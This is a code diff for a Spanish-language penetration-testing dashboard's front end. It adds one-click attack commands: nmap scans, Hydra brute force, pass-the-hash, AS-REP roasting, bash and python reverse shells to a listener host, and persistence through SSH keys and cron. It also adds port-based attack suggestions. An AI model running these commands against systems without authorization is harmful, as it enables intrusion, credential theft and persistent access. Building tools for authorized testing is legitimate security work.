@@ -51,7 +51,7 @@ window.hpOn = function(event, p){
   else if(event==='service'){ addService(p.port,p.svc); }
   else if(event==='finding'){ const d=(p.svc||'')+(p.cve?(' '+p.cve):'')+(p.cvss?(' · CVSS '+p.cvss):''); addFinding(p.sev,p.where,d); }
   else if(event==='toast'){ termLine('m','• '+p); }
-  else if(event==='intel'){ UI.intel=p; termLine('m','• análisis listo — abre «Análisis inteligente»'); goSection('analisis'); }
+  else if(event==='intel'){ UI.intel=p; setRunning(false); termLine('m','• análisis listo — abre «Análisis inteligente»'); goSection('analisis'); renderNextStep(); }
   else if(event==='record'){ $('#rec-ind').classList.toggle('hide',!p.on); if(p.on&&p.path) termLine('m','● grabando en '+p.path); else if(!p.on) termLine('m','● grabación detenida'); }
   else if(event==='sysinfo'){ if(p.cpu!=null)$('#m-cpu').textContent=p.cpu+'%'; if(p.ram!=null)$('#m-ram').textContent=p.ram+'%'; }
 };
@@ -79,8 +79,30 @@ function refreshPhases(){
   order.forEach((ph,i)=>{ const s=document.querySelector(`.step[data-ph="${ph}"]`); if(!s)return;
     s.classList.remove('done','cur','pend'); s.classList.add(i<ci?'done':i===ci?'cur':'pend');
     const ic=s.querySelector('.chk i'); ic.className='ti '+(i<ci?'ti-circle-check':i===ci?'ti-circle-dot':'ti-circle'); });
-  const steps={recon:'Corre Reconocimiento (Nmap) para detectar puertos.',enum:'Enumera cada servicio detectado.',exp:'Revisa hallazgos y pasa a Explotación.'};
-  $('#nextstep').textContent = !UI.ip ? 'Fija el objetivo (IP) arriba y pulsa FIJAR.' : steps[cur];
+  renderNextStep();
+}
+function goTerm(){ if(cmdIn) cmdIn.focus(); }
+function renderNextStep(){
+  const nx=$('#nextstep'); if(!nx) return;
+  if(!UI.ip){ nx.innerHTML='Fija el objetivo (IP) arriba y pulsa <b>FIJAR</b>.'; return; }
+  let items=[];
+  if(!UI.ports.length){
+    items.push(['Correr Nmap completo','nmap -sS -p- -T4 --min-rate 2000 -oA nmap/allports {IP}']);
+    items.push(['O análisis automático','__analyze__']);
+  } else {
+    const seen=new Set();
+    detectedKinds().forEach(k=>(SVC_SUGG[k]||[]).forEach(a=>{ if(seen.has(a[1])||items.length>=5)return; seen.add(a[1]); items.push(a); }));
+    if(!items.length) items.push(['Enumerar servicios','nmap -sVC -oA nmap/serv {IP}']);
+  }
+  nx.innerHTML='';
+  const row=document.createElement('div'); row.className='act-row';
+  items.forEach(a=>{ const b=mkBtn(a[0],'var(--green)','#1c5a3e'); b.onclick=()=>{ runAction(a[1]); goTerm(); }; row.appendChild(b); });
+  nx.appendChild(row);
+  if(UI.intel && UI.intel.next && UI.intel.next.length){
+    const t=el('<div style="margin-top:8px;font-size:11px" class="muted"></div>');
+    t.innerHTML=UI.intel.next.map(n=>'→ '+esc(n)).join('<br>');
+    nx.appendChild(t);
+  }
 }
 function refreshProgress(){
   const order=['recon','enum','exp','post','rep'], cur=phaseState(), ci=order.indexOf(cur);
@@ -165,18 +187,21 @@ if(anBtn) anBtn.onclick=()=>{
   if(hasBackend()) api().analyze(); else { termLine('m','(demo) análisis solo con backend'); setRunning(false); }
 };
 
-// acciones reales por sección (lanzan el comando en la terminal)
+// ---- catálogo base por sección (siempre disponible) ----
 const ACTIONS={
   scanner:[
-    ['Ping (vivo?)','ping -c1 -W2 {IP}'],
+    ['Ping (¿vivo?)','ping -c1 -W2 {IP}'],
     ['Nmap · todos los puertos TCP','nmap -sS -p- -T4 --min-rate 2000 -oA nmap/allports {IP}'],
     ['Nmap · versiones + scripts','nmap -sVC -oA nmap/serv {IP}'],
     ['Nmap · UDP top 100','sudo nmap -sU --top-ports 100 --open -oN nmap/udp.nmap {IP}'],
+    ['Nmap · scripts vuln','nmap -sV --script vuln -oA nmap/vuln {IP}'],
+    ['Análisis automático (identifica por ti)','__analyze__'],
   ],
   osint:[
     ['whois','whois {IP}'],
     ['Subdominios (subfinder)','subfinder -d {DOM}'],
-    ['DNS (dig ANY)','dig any {DOM}'],
+    ['DNS (dig ANY)','dig any {DOM} @{IP}'],
+    ['Transferencia de zona (AXFR)','dig axfr {DOM} @{IP}'],
   ],
   mapa:[
     ['Descubrir hosts (ping sweep)','nmap -sn {IP}/24 -oN nmap/hosts.nmap'],
@@ -185,42 +210,146 @@ const ACTIONS={
   servicios:[
     ['Nmap versiones + scripts','nmap -sVC -oA nmap/serv {IP}'],
     ['Banners (whatweb)','whatweb http://{IP}'],
+    ['Re-analizar todo','__analyze__'],
   ],
   vulns:[
     ['Nmap vuln scan (CVE/CVSS)','nmap -sV --script vuln -oA nmap/vuln {IP}'],
     ['Searchsploit (desde serv.nmap)','searchsploit --nmap nmap/serv.nmap'],
   ],
   exploit:[
-    ['Metasploit','msfconsole'],
-    ['SQLMap','sqlmap -u http://{IP}'],
+    ['Buscar exploits del escaneo','searchsploit --nmap nmap/serv.nmap'],
+    ['Copiar un exploit por ID','searchsploit -m <id>'],
+    ['Metasploit','msfconsole -q'],
+    ['SQLMap (web)','sqlmap -u "http://{IP}/?id=1" --batch'],
+    ['Hydra · SSH','hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://{IP}'],
+    ['Hydra · login web','hydra -L users.txt -P rockyou.txt {IP} http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"'],
   ],
   shells:[
     ['Listener (nc)','nc -lvnp 4444'],
-    ['Servir archivos (http.server)','python3 -m http.server 8000'],
+    ['Listener (rlwrap+nc)','rlwrap nc -lvnp 4444'],
+    ['Servir archivos','python3 -m http.server 8000'],
+    ['Estabilizar TTY','python3 -c "import pty;pty.spawn(\'/bin/bash\')"'],
+    ['Reverse shell bash','bash -i >& /dev/tcp/{LHOST}/4444 0>&1'],
+    ['Reverse shell python','python3 -c \'import socket,os,pty;s=socket.socket();s.connect(("{LHOST}",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")\''],
   ],
   privesc:[
-    ['Descargar linpeas','wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh -O loot/linpeas.sh'],
+    ['sudo -l','sudo -l'],
+    ['id / grupos','id'],
     ['Buscar SUID','find / -perm -4000 -type f 2>/dev/null'],
+    ['Capabilities','getcap -r / 2>/dev/null'],
+    ['Cron del sistema','cat /etc/crontab; ls -la /etc/cron.*'],
+    ['¿/etc/passwd escribible?','ls -l /etc/passwd'],
+    ['Kernel / SO','uname -a; cat /etc/os-release'],
+    ['Descargar linpeas','wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh -O loot/linpeas.sh && chmod +x loot/linpeas.sh'],
+    ['Correr linpeas','loot/linpeas.sh | tee loot/linpeas.txt'],
+  ],
+  lateral:[
+    ['netexec smb (spray)','netexec smb {IP} -u users.txt -p pass.txt'],
+    ['psexec (impacket)','impacket-psexec DOM/USER@{IP}'],
+    ['wmiexec (impacket)','impacket-wmiexec DOM/USER@{IP}'],
+    ['Pass-the-hash (evil-winrm)','evil-winrm -i {IP} -u Administrator -H <hash>'],
+    ['BloodHound (recolección)','bloodhound-python -d {DOM} -u USER -p PASS -ns {IP} -c all'],
+  ],
+  persist:[
+    ['Añadir clave SSH','mkdir -p ~/.ssh && echo "<tu_pubkey>" >> ~/.ssh/authorized_keys'],
+    ['Cron de persistencia','(crontab -l 2>/dev/null; echo "* * * * * <cmd>") | crontab -'],
   ],
   tools:[
     ['Nmap','nmap -sCV {IP}'],['Gobuster','gobuster dir -u http://{IP} -w /usr/share/wordlists/dirb/common.txt -t 40'],
-    ['Nikto','nikto -h http://{IP}'],['enum4linux','enum4linux-ng -A {IP}'],
-    ['smbclient','smbclient -L //{IP}/ -N'],['ffuf','ffuf -u http://{IP}/FUZZ -w /usr/share/wordlists/dirb/common.txt'],
+    ['Nikto','nikto -h http://{IP}'],['enum4linux-ng','enum4linux-ng -A {IP}'],
+    ['smbclient','smbclient -L //{IP}/ -N'],['smbmap','smbmap -H {IP}'],
+    ['ffuf','ffuf -u http://{IP}/FUZZ -w /usr/share/wordlists/dirb/common.txt'],['feroxbuster','feroxbuster -u http://{IP}'],
+    ['showmount (NFS)','showmount -e {IP}'],['evil-winrm','evil-winrm -i {IP} -u USER -p PASS'],
   ],
   doctor:[
-    ['Ver herramientas instaladas','for t in nmap gobuster ffuf nikto hydra enum4linux-ng smbclient searchsploit; do command -v $t >/dev/null && echo "[ok] $t" || echo "[falta] $t"; done'],
+    ['Ver herramientas instaladas','for t in nmap gobuster ffuf feroxbuster nikto whatweb hydra enum4linux-ng smbclient smbmap searchsploit netexec impacket-psexec evil-winrm kerbrute showmount; do command -v $t >/dev/null && echo "[ok] $t" || echo "[falta] $t"; done'],
+    ['Instalar faltantes (apt)','sudo apt update && sudo apt install -y nmap gobuster ffuf feroxbuster nikto whatweb hydra smbclient smbmap exploitdb nfs-common'],
+    ['impacket + evil-winrm','sudo apt install -y python3-impacket evil-winrm'],
+    ['Arreglar netexec','pipx install netexec || pip install --break-system-packages -U netexec'],
   ],
 };
+
+// ---- motor de sugerencias según lo detectado (puertos/servicios) ----
+const SVC_SUGG={
+  ftp:  [['FTP anónimo','ftp {IP}'],['Exploits del servicio FTP','searchsploit <producto_ftp>']],
+  ssh:  [['Fuerza bruta SSH','hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://{IP}']],
+  http: [['Directorios (gobuster)','gobuster dir -u http://{IP} -w /usr/share/wordlists/dirb/common.txt -t 40'],['Nikto','nikto -h http://{IP}'],['whatweb','whatweb http://{IP}'],['Exploits web (searchsploit)','searchsploit <cms/versión>']],
+  smb:  [['enum4linux-ng','enum4linux-ng -A {IP}'],['Listar shares','smbclient -L //{IP}/ -N'],['smbmap','smbmap -H {IP}'],['netexec smb','netexec smb {IP} -u "" -p ""']],
+  nfs:  [['Ver exports NFS','showmount -e {IP}'],['Montar export','sudo mkdir -p /mnt/nfs && sudo mount -t nfs {IP}:/ruta /mnt/nfs']],
+  rpc:  [['Ver exports NFS','showmount -e {IP}']],
+  ldap: [['ldapsearch (base)','ldapsearch -x -H ldap://{IP} -s base namingcontexts']],
+  kerb: [['Enum usuarios (kerbrute)','kerbrute userenum -d {DOM} --dc {IP} users.txt'],['AS-REP roast (GetNPUsers)','impacket-GetNPUsers {DOM}/ -no-pass -usersfile users.txt -dc-ip {IP} -request -format hashcat']],
+  mysql:[['Cliente MySQL','mysql -h {IP} -u root -p'],['Exploits MySQL','searchsploit mysql']],
+  mssql:[['mssqlclient','impacket-mssqlclient DOM/USER@{IP} -windows-auth']],
+  rdp:  [['Conectar RDP','xfreerdp /u:USER /p:PASS /v:{IP} /cert:ignore']],
+  winrm:[['Evil-WinRM','evil-winrm -i {IP} -u USER -p PASS']],
+  redis:[['Conectar Redis','redis-cli -h {IP}']],
+};
+function portKind(port,name){
+  name=(name||'').toLowerCase(); port=String(port);
+  if(['80','443','8080','8000','8443','8888','8081','3000'].includes(port)||name.includes('http')) return 'http';
+  if(port==='21'||name.includes('ftp')) return 'ftp';
+  if(port==='22'||name.includes('ssh')) return 'ssh';
+  if(['139','445'].includes(port)||name.includes('smb')||name.includes('microsoft-ds')||name.includes('netbios')) return 'smb';
+  if(port==='2049'||name.includes('nfs')) return 'nfs';
+  if(port==='111'||name.includes('rpcbind')) return 'rpc';
+  if(['389','636','3268'].includes(port)||name.includes('ldap')) return 'ldap';
+  if(port==='88'||name.includes('kerber')) return 'kerb';
+  if(port==='3306'||name.includes('mysql')) return 'mysql';
+  if(port==='1433'||name.includes('ms-sql')||name.includes('mssql')) return 'mssql';
+  if(port==='3389'||name.includes('rdp')||name.includes('ms-wbt')) return 'rdp';
+  if(['5985','5986'].includes(port)||name.includes('winrm')||name.includes('wsman')) return 'winrm';
+  if(port==='6379'||name.includes('redis')) return 'redis';
+  return null;
+}
+function detectedKinds(){ const k=new Set(); UI.ports.forEach(p=>{ const x=portKind(p,svcName[p]); if(x)k.add(x); }); return k; }
+const VIEW_KINDS={
+  scanner:'*', servicios:'*', vulns:'*', privesc:'*', mapa:'*', persist:'*', tools:'*',
+  exploit:['ftp','http','smb','nfs','ldap','kerb','mysql','mssql','redis'],
+  shells:['http','ftp','smb'],
+  osint:['http'],
+  lateral:['smb','kerb','ldap','winrm','rdp','mssql'],
+};
+function contextActions(view){
+  const want=VIEW_KINDS[view]; if(!want) return [];
+  const out=[], seen=new Set();
+  detectedKinds().forEach(k=>{
+    if(want!=='*' && !want.includes(k)) return;
+    (SVC_SUGG[k]||[]).forEach(a=>{ if(seen.has(a[1]))return; seen.add(a[1]); out.push(a); });
+  });
+  return out;
+}
+const subCmd=c=>String(c).replace(/\{IP\}/g,UI.ip||'<IP>').replace(/\{DOM\}/g,($('#in-dom').value.trim()||'<DOM>')).replace(/\{LHOST\}/g,UI.lhost||'<LHOST>');
+function runAction(raw){
+  if(raw==='__analyze__'){ const b=$('#btn-analyze'); if(b)b.click(); return; }
+  const s=subCmd(raw);
+  if(s.includes('<IP>')){ termLine('err','Fija el objetivo (IP) arriba primero.'); return; }
+  launch(s);
+}
+function mkBtn(label,color,border){ const b=el('<button class="btn"><i class="ti ti-player-play" style="font-size:12px;vertical-align:-1px"></i> '+esc(label)+'</button>'); b.style.color=color; b.style.borderColor=border; return b; }
 function renderActions(v){
-  const acts=ACTIONS[v]; if(!acts) return;
-  const box=$('#gv-desc');
-  let h='<div style="display:flex;flex-wrap:wrap;gap:8px;margin-top:14px">';
-  acts.forEach((a,i)=>{ h+=`<button class="btn act-btn" data-i="${i}" style="border-color:var(--line);color:var(--cyan)"><i class="ti ti-player-play" style="font-size:13px;vertical-align:-1px"></i> ${esc(a[0])}</button> <button class="btn act-edit" data-i="${i}" title="editar antes de ejecutar" style="border-color:var(--line);color:var(--muted);padding:6px 8px"><i class="ti ti-pencil"></i></button>`; });
-  h+='</div><p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ lo carga en la terminal para editarlo antes.</p>';
-  box.insertAdjacentHTML('beforeend',h);
-  const sub=c=>c.replace(/\{IP\}/g,UI.ip||'<IP>').replace(/\{DOM\}/g,($('#in-dom').value.trim()||'<DOM>'));
-  box.querySelectorAll('.act-btn').forEach(b=>b.onclick=()=>{ if(!UI.ip&&acts[+b.dataset.i][1].includes('{IP}')){termLine('err','Fija el objetivo (IP) arriba primero.');return;} launch(sub(acts[+b.dataset.i][1])); });
-  box.querySelectorAll('.act-edit').forEach(b=>b.onclick=()=>{ cmdIn.value=sub(acts[+b.dataset.i][1]); cmdIn.focus(); });
+  const base=ACTIONS[v]||[], ctx=contextActions(v);
+  if(!base.length && !ctx.length) return;
+  const box=$('#gv-desc'), wrap=document.createElement('div'); wrap.className='acts';
+  if(ctx.length){
+    wrap.appendChild(el('<div class="sugg-h"><i class="ti ti-sparkles" style="color:var(--green)"></i> Sugerido para tu objetivo <span class="muted" style="font-weight:400">· según lo detectado</span></div>'));
+    const row=document.createElement('div'); row.className='act-row';
+    ctx.forEach(a=>{ const b=mkBtn(a[0],'var(--green)','#1c5a3e'); b.onclick=()=>runAction(a[1]); row.appendChild(b); });
+    wrap.appendChild(row);
+  }
+  if(base.length){
+    wrap.appendChild(el('<div class="sugg-h" style="margin-top:14px"><i class="ti ti-list"></i> Catálogo</div>'));
+    const row=document.createElement('div'); row.className='act-row';
+    base.forEach(a=>{
+      const b=mkBtn(a[0],'var(--cyan)','var(--line)'); b.onclick=()=>runAction(a[1]);
+      const e2=el('<button class="btn" title="editar antes de ejecutar"><i class="ti ti-pencil"></i></button>'); e2.style.color='var(--muted)'; e2.style.borderColor='var(--line)'; e2.style.padding='6px 8px';
+      e2.onclick=()=>{ cmdIn.value=subCmd(a[1]); cmdIn.focus(); };
+      row.appendChild(b); row.appendChild(e2);
+    });
+    wrap.appendChild(row);
+  }
+  wrap.appendChild(el('<p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ lo carga en la terminal para editarlo. Las sugerencias verdes cambian según los puertos/servicios detectados.</p>'));
+  box.appendChild(wrap);
 }
 function renderVulns(){
   const box=$('#gv-desc');
@@ -279,10 +408,24 @@ document.addEventListener('keydown', e=>{
   else if(k==='s'){ saveNotes(); e.preventDefault(); }
 });
 
-// ---- zoom (Ctrl + / Ctrl - / Ctrl 0, y Ctrl+rueda) ----
+// ---- zoom (botones A- / A+, Ctrl + / Ctrl - / Ctrl 0, y Ctrl+rueda) ----
 let _zoom = parseFloat(localStorage.getItem('hp_zoom')) || 1;
-function applyZoom(){ _zoom=Math.min(2,Math.max(0.6,_zoom)); document.body.style.zoom=_zoom; localStorage.setItem('hp_zoom',_zoom); }
+function zlbl(){ const l=$('#z-lbl'); if(l) l.textContent=Math.round(_zoom*100)+'%'; }
+function applyZoom(){ _zoom=Math.min(2,Math.max(0.6,_zoom)); document.body.style.zoom=_zoom; document.documentElement.style.zoom=_zoom; localStorage.setItem('hp_zoom',_zoom); zlbl(); }
 applyZoom();
+{ const zi=$('#z-in'),zo=$('#z-out'); if(zi)zi.onclick=()=>{_zoom+=0.1;applyZoom();}; if(zo)zo.onclick=()=>{_zoom-=0.1;applyZoom();}; }
+// ---- fases clicables (saltan a su sección) ----
+const PH_SEC={recon:'scanner',enum:'servicios',exp:'exploit',post:'privesc',rep:'informes'};
+document.querySelectorAll('.flow .step').forEach(s=>{ s.style.cursor='pointer'; s.title='Ir a esta fase'; s.onclick=()=>{ const sec=PH_SEC[s.dataset.ph]; if(sec) goSection(sec); }; });
+// ---- redimensionar paneles (persistente) ----
+(function(){
+  const root=document.documentElement.style;
+  const rt=localStorage.getItem('hp_termh'); if(rt) root.setProperty('--termh',rt);
+  const rr=localStorage.getItem('hp_rightw'); if(rr) root.setProperty('--rightw',rr);
+  function drag(handle,move){ if(!handle)return; handle.addEventListener('mousedown',e=>{ e.preventDefault(); const mv=ev=>move(ev); const up=()=>{document.removeEventListener('mousemove',mv);document.removeEventListener('mouseup',up);document.body.style.userSelect='';}; document.body.style.userSelect='none'; document.addEventListener('mousemove',mv); document.addEventListener('mouseup',up); }); }
+  drag($('#rsz-term'), ev=>{ const h=Math.min(window.innerHeight-170,Math.max(90,window.innerHeight-ev.clientY-26)); root.setProperty('--termh',h+'px'); localStorage.setItem('hp_termh',h+'px'); });
+  drag($('#rsz-right'), ev=>{ const w=Math.min(520,Math.max(170,window.innerWidth-ev.clientX)); root.setProperty('--rightw',w+'px'); localStorage.setItem('hp_rightw',w+'px'); });
+})();
 document.addEventListener('keydown', e=>{
   if(!e.ctrlKey) return;
   if(e.key==='+'||e.key==='='){ _zoom+=0.1; applyZoom(); e.preventDefault(); }
@@ -293,4 +436,4 @@ document.addEventListener('wheel', e=>{ if(e.ctrlKey){ _zoom+=(e.deltaY<0?0.1:-0
 
 // init
 refreshPhases(); refreshProgress();
-window.addEventListener('pywebviewready', ()=>{ api().get_state().then(st=>{ if(st){ if(st.cwd){UI.cwd=st.cwd;ps.textContent=promptStr();} } }); loadNotes(); });
+window.addEventListener('pywebviewready', ()=>{ api().get_state().then(st=>{ if(st){ if(st.cwd){UI.cwd=st.cwd;ps.textContent=promptStr();} if(st.lhost){UI.lhost=st.lhost;} } }); loadNotes(); });
